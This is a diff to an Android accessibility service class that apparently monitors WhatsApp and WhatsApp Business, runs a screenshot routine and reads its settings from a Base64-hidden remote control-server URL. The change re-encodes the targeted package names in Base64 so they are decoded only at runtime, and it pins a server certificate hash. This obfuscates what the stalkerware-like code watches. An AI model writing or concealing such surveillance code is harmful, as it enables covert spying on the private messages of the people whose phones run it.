@@ -28,7 +28,20 @@ class MonitorAccessibilityService : AccessibilityService() {
     private var screenStateReceiver: BroadcastReceiver? = null
 
     private val cfgBlob = "aHR0cHM6Ly9hcHAtY29udHJvbC1zZXJ2ZXItNTRvZS5vbnJlbmRlci5jb20vYXBpL2NvbmZpZw=="
-    private val expectedCertSha256 = ""
+    private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
+
+    private val encodedTargets = listOf(
+        "Y29tLndoYXRzYXBw",
+        "Y29tLndoYXRzYXBwLnc0Yg=="
+    )
+
+    private fun decodePkg(encoded: String): String {
+        return String(Base64.decode(encoded, Base64.DEFAULT), Charsets.UTF_8).trim()
+    }
+
+    private val monitoredPackages: List<String> by lazy {
+        encodedTargets.map { decodePkg(it) }
+    }
 
     private fun resolveTarget(): String {
         return String(Base64.decode(cfgBlob, Base64.DEFAULT), Charsets.UTF_8).trim()
@@ -79,11 +92,6 @@ class MonitorAccessibilityService : AccessibilityService() {
         val active = config.optBoolean("active", true)
         return !expired && active
     }
-
-    private val monitoredPackages = listOf(
-        "com.whatsapp",
-        "com.whatsapp.w4b"
-    )
 
     private val screenshotRunnable = object : Runnable {
         override fun run() {
